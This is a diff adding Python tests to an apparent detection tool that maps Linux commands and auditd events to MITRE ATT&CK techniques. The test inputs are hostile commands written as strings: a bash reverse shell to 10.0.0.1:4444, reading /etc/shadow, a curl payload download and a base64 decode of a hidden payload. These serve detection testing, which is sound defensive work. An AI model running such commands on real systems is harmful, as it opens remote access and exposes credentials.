@@ -380,3 +380,29 @@ def test_wrappers_sync_tool_unchanged():
     wrapped = _compose(sync_tool)
     assert not inspect.iscoroutinefunction(wrapped)
     assert wrapped() == {"total_hits": 2}
+
+
+# ---------------------------------------------------------------------------
+# WS-3a — CONTENT_PATTERNS must cover Linux behaviours, and the ioc_analysis
+# content scan must read auditbeat process.title / process.name (no command_line).
+# ---------------------------------------------------------------------------
+
+
+def test_content_patterns_cover_linux_behaviours():
+    techs, _, _ = enrich(content="base64 -d /var/tmp/.cache/payload")
+    assert "T1140" in techs
+    techs, _, _ = enrich(content="cat /etc/shadow")
+    assert "T1003.008" in techs
+    techs, _, _ = enrich(content="bash -c 'bash -i >& /dev/tcp/10.0.0.1/4444 0>&1'")
+    assert "T1059.004" in techs
+    techs, _, _ = enrich(content="curl -o /tmp/x http://10.50.1.99/payload")
+    assert "T1105" in techs
+
+
+def test_ioc_analysis_maps_auditd_process_title_and_name():
+    from src.clients.common.ioc_analysis import IoCAnalysisClient
+    an = IoCAnalysisClient.__new__(IoCAnalysisClient)
+    event = {"_source": {"event": {"module": "auditd"},
+                         "process": {"title": "base64 -d /var/tmp/.cache/x", "name": "base64"}}}
+    techs = an._map_to_mitre_attack([event])
+    assert "T1140" in {t["technique_id"] for t in techs}
